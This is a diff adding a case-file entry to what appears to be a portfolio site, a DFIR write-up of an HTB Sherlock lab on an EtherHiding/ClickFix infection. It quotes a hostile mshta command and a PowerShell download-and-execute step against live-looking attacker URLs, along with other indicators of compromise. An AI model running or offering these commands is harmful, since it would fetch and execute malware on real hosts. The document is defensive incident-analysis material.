@@ -28,6 +28,72 @@ export interface CaseFile {
 
 export const cases: CaseFile[] = [
   {
+    id: 'cf-sherlock-chameleon',
+    codename: 'Sherlock: Chameleon — ClearShort EtherHiding & ClickFix Chain',
+    domain: 'dfir',
+    date: '2026-12',
+    summary:
+      'Web3-backed initial access & Windows KAPE triage forensics (HTB Sherlock #1938, 9/9 tasks). Traced a compromised WordPress page (tienglao.com) running UNC5142 ClearShort over BNB Smart Chain Testnet EtherHiding contracts, reconstructed ClickFix Win+R mshta execution via RunMRU/Prefetch/WebCache, and dissected a 4-stage fileless PowerShell to Fiber shellcode loader.',
+    role: 'Lead DFIR & Threat Intelligence Analyst',
+    techniques: [
+      { attackId: 'T1189', name: 'Drive-by Compromise (WordPress ClearShort)' },
+      { attackId: 'T1102', name: 'Web Service: EtherHiding (BSC Smart Contracts)' },
+      { attackId: 'T1204.004', name: 'User Execution: Malicious Copy and Paste (ClickFix)' },
+      { attackId: 'T1218.005', name: 'System Binary Proxy Execution: Mshta' },
+      { attackId: 'T1059.001', name: 'PowerShell Fileless IEX & Fiber Shellcode Injection' },
+    ],
+    scope: {
+      summary:
+        'Target: SOC L2/L3, Incident Responders, CTI Analysts. Scope: KAPE triage VHDX (WIN-SQGD1B17I85: NTUSER.DAT RunMRU, Edge History, WebCacheV01.dat, Prefetch, Windows PowerShell & PowerShell Operational EVTX) and compromised webpage capture (Web Data/Site.html). No live connections made to attacker C2 domains; public BSC Testnet state inspected strictly read-only via eth_call. All timestamps UTC.',
+      tools: [
+        { tool: 'dissect.target + Chainsaw + python-registry', purpose: 'Extract and parse VHDX EVTX (EID 400/403/4104), NTUSER.DAT RunMRU, Prefetch, and WinINet WebCacheV01.dat' },
+        { tool: 'Python + Node.js VM (Offline)', purpose: 'Deobfuscate Site.html ClearShort data-URI script, decode $kkzik hex-sub PowerShell, and reassemble 450-chunk XOR script' },
+        { tool: 'BSC Testnet Read-Only JSON-RPC (eth_call)', purpose: 'Query smart contracts 0xA1decFB7... and 0x46790e2A... via selector 0x6d4ce63c (get())' },
+      ],
+    },
+    glossary: [
+      { term: 'EtherHiding', definition: 'Abuse of public blockchain smart contracts (BNB Smart Chain / Testnet) as immutable, takedown-resistant payload storage queried via eth_call' },
+      { term: 'ClearShort', definition: 'UNC5142 multi-stage JavaScript downloader framework (successor to ClearFake) delivering OS-aware ClickFix lures' },
+      { term: 'ClickFix (T1204.004)', definition: 'Fake CAPTCHA/verification overlay copying a malicious command to the clipboard and coaching the victim to run Win+R -> Ctrl+V -> Enter' },
+      { term: 'Function Selector 0x6d4ce63c', definition: 'First 4 bytes of keccak256("get()") passed in eth_call data field to retrieve on-chain payload strings without gas' },
+    ],
+    timeline: [
+      { time: '11:26:32', artefact: 'Edge History SQLite + Site.html', finding: 'Victim visited compromised WordPress site https://tienglao.com/ loading ClearShort loader -> BSC Testnet eth_call(0x6d4ce63c) to 0xA1decFB7... -> Windows contract 0x46790e2A...' },
+      { time: '11:26:48', artefact: 'NTUSER.DAT RunMRU + MSHTA Prefetch + WebCache', finding: 'ClickFix Win+R execution: mshta https://shine.mintspr1ng.ru/zrdsnmxc\\1 (RunMRU .085Z, Prefetch .131Z, TLS cert mintspr1ng.ru)' },
+      { time: '11:26:53', artefact: 'Windows PowerShell EID 400 (PID 1636)', finding: 'mshta spawned encoded PowerShell ($kkzik hex-substitution loader) decoding into Stage-4 launcher' },
+      { time: '11:26:54', artefact: 'PowerShell Operational EID 4104 Rec 69 (PID 2580)', finding: 'In-memory IEX launcher ($ΔPSHX) spawned hidden 32-bit SysWOW64\\powershell.exe (PID 6040)' },
+      { time: '11:26:55', artefact: 'PowerShell Operational EID 4104 Rec 73 (PID 6040)', finding: 'Net.WebClient.DownloadString + Invoke-Expression fetched https://XTcCOyZ.ic0n1cvalley.com/wflagging' },
+      { time: '11:27:29', artefact: 'PowerShell Operational EID 4104 Rec 74–523', finding: 'Executed 6.85 MB (450-chunk) XOR-obfuscated decoder script in memory' },
+      { time: '11:27:30', artefact: 'PowerShell Operational EID 4104 Rec 524 + WinPS 403', finding: '5,698-byte Fiber shellcode loader targeted MediaFire .bin payload (VirtualAlloc/VirtualProtect/SwitchToFiber); engine stopped .647Z' },
+    ],
+    iocs: [
+      'Compromised Site & Actor: https://tienglao.com/ | UNC5142 | ClearShort + EtherHiding',
+      'BSC Testnet Contracts: 0xA1decFB75C8C0CA28C10517ce56B710baf727d2e (Stage-1) | 0x46790e2Ac7F3CA5a7D1bfCe312d11E91d23383Ff (Windows Stage-2) | Selector 0x6d4ce63c (eth_call)',
+      'ClickFix Command (RunMRU): mshta https://shine.mintspr1ng.ru/zrdsnmxc\\1',
+      'Malicious Staging URLs: https://XTcCOyZ.ic0n1cvalley.com/wflagging | https://www.mediafire.com/file_premium/w61ajymfpwwnvk2/638990128414486547.bin/file',
+      'Host & Evidence SHA-256: WIN-SQGD1B17I85 | Archive 215ebbaeea8965f0d3702a2d79f2fa9eeca93a45445c6d219943a7e0929a9c13',
+    ],
+    recommendations: [
+      'Block mshta.exe via WDAC/AppLocker and disable the Win+R Run dialog (NoRun GPO) for standard users to neutralize ClickFix (D3-EAL).',
+      'Enforce PowerShell Constrained Language Mode (CLM) and SIEM alerting on SysWOW64\\powershell.exe, -enc, Net.WebClient, and Fiber API delegates in EID 4104 (D3-PSA / D3-SFA).',
+      'Monitor or block browser-originating JSON-RPC eth_call traffic to public blockchain RPC endpoints (bnbchain.org:8545 / binance.org:8545) at the Secure Web Gateway (D3-OTF).',
+      'Deploy strict Content Security Policy (CSP) disallowing data: script URIs and FIM on CMS themes/plugins to detect single-tag ClearShort injections (D3-FIM).',
+    ],
+    writeup: `### HTB Sherlock: Chameleon (ID: 1938 — Medium) — 9/9 Tasks Verified
+
+**Executive Summary**
+On \`2025-11-22 11:26:32 UTC\`, \`Administrator\` on \`WIN-SQGD1B17I85\` visited compromised WordPress site \`https://tienglao.com/\`, triggering **UNC5142**'s **ClearShort** multi-stage downloader over **EtherHiding** on BNB Smart Chain Testnet.
+
+**Blockchain & ClickFix Chain**
+- **On-Chain Staging:** Injected Base64 data-URI script in \`Site.html\` invoked \`eth_call\` with selector \`0x6d4ce63c\` (\`get()\`) against Stage-1 contract \`0xA1decFB75C8C0CA28C10517ce56B710baf727d2e\`, routing Windows victims to Stage-2 ClickFix contract \`0x46790e2Ac7F3CA5a7D1bfCe312d11E91d23383Ff\`.
+- **Host Execution:** Victim pasted \`mshta https://shine.mintspr1ng.ru/zrdsnmxc\` into \`Win+R\` (\`RunMRU\` \`11:26:48 UTC\`, cross-validated via \`MSHTA.EXE\` Prefetch and WinINet \`WebCacheV01.dat\`), launching a 4-stage fileless PowerShell chain (\`11:26:53\` -> \`11:26:54 UTC\` in-memory IEX -> \`https://XTcCOyZ.ic0n1cvalley.com/wflagging\` -> 450-chunk XOR script -> Fiber shellcode loader).`,
+    outcomeMetric: '9/9 tasks verified · ClearShort/EtherHiding contracts decoded · Full ClickFix-to-Fiber PS chain',
+    links: [
+      { kind: 'writeup', url: '/porto-BT/writeups/sherlock-chameleon/WRITEUP_MASTER.md', label: 'Master Playbook' },
+      { kind: 'repo', url: '/porto-BT/writeups/sherlock-chameleon/deobfuscate_etherhiding.py', label: 'deobfuscate_etherhiding.py' },
+    ],
+  },
+  {
     id: 'cf-sherlock-broken-tab',
     codename: 'Sherlock: Broken Tab — CVE-2026-2441 Crash & Mythic C2 Extension',
     domain: 'dfir',
